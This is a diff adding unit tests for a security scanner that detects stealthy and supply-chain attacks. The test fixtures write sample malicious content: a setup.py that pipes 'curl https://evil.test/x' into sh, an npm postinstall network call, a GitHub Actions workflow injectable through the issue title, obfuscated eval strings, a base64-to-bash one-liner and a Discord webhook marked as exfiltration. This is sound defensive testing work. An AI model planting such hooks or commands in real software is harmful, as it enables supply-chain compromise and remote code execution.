@@ -14,6 +14,7 @@ from project import read_project
 from redos import verify_redos
 from secrets_scan import scan_secrets
 from static_audit import audit_python_static
+from stealth import scan_stealth
 from taint import analyze_python_taint_source
 
 
@@ -511,6 +512,56 @@ class TestMenuUX(unittest.TestCase):
         }
         self.assertIn("[HIGH]", _to_markdown(res))
         self.assertIn("[HIGH]", _to_advisory_markdown(res))
+
+
+class TestStealthAndSupplyChain(unittest.TestCase):
+    def test_trojan_source_bidi_and_zero_width(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            with open(os.path.join(tmp, "auth.py"), "w", encoding="utf-8") as h:
+                h.write("access = 'user'\n# \u202eCheck if admin\n")
+            with open(os.path.join(tmp, "zw.js"), "w", encoding="utf-8") as h:
+                h.write("const is\u200bAdmin = true;\n")
+            _, findings = scan_stealth(tmp)
+            rules = {(f.file, f.rule) for f in findings}
+            self.assertIn(("auth.py", "trojan-source"), rules)
+            self.assertIn(("zw.js", "trojan-source"), rules)
+
+    def test_supply_chain_hooks_and_gha_injection(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            os.makedirs(os.path.join(tmp, ".github", "workflows"))
+            with open(os.path.join(tmp, "setup.py"), "w", encoding="utf-8") as h:
+                h.write("import os\nos.system('curl https://evil.test/x | sh')\n")
+            with open(os.path.join(tmp, "package.json"), "w", encoding="utf-8") as h:
+                json.dump({"name": "x", "scripts": {"postinstall": "node -e \"require('http').get('http://x')\""}}, h)
+            with open(os.path.join(tmp, ".github", "workflows", "ci.yml"), "w", encoding="utf-8") as h:
+                h.write(
+                    "jobs:\n  triage:\n    steps:\n"
+                    "      - name: Echo\n"
+                    "        run: |\n"
+                    "          echo \"${{ github.event.issue.title }}\"\n"
+                )
+            _, findings = scan_stealth(tmp)
+            rules = {(f.file.replace("\\", "/"), f.rule) for f in findings}
+            self.assertIn(("setup.py", "supply-chain-hook"), rules)
+            self.assertIn(("package.json", "supply-chain-hook"), rules)
+            self.assertIn((".github/workflows/ci.yml", "gha-script-injection"), rules)
+
+    def test_obfuscated_payloads_and_exfil_webhook(self):
+        with tempfile.TemporaryDirectory() as tmp:
+            with open(os.path.join(tmp, "dropper.py"), "w", encoding="utf-8") as h:
+                h.write(
+                    "x = '\\x65\\x76\\x61\\x6c\\x28\\x31\\x29\\x0a'\n"
+                    "y = chr(101)+chr(118)+chr(97)+chr(108)+chr(40)+chr(49)+chr(41)\n"
+                    "z = __import__('os')\n"
+                    "w = 'https://discord.com/api/webhooks/123456789/abcdef_123456'\n"
+                )
+            with open(os.path.join(tmp, "run.sh"), "w", encoding="utf-8") as h:
+                h.write("echo ZWNobyAx | base64 -d | bash\n")
+            _, findings = scan_stealth(tmp)
+            rules = {f.rule for f in findings}
+            self.assertIn("obfuscated-exec", rules)
+            self.assertIn("exfil-webhook", rules)
+            self.assertGreaterEqual(len(findings), 5)
 
 
 if __name__ == "__main__":
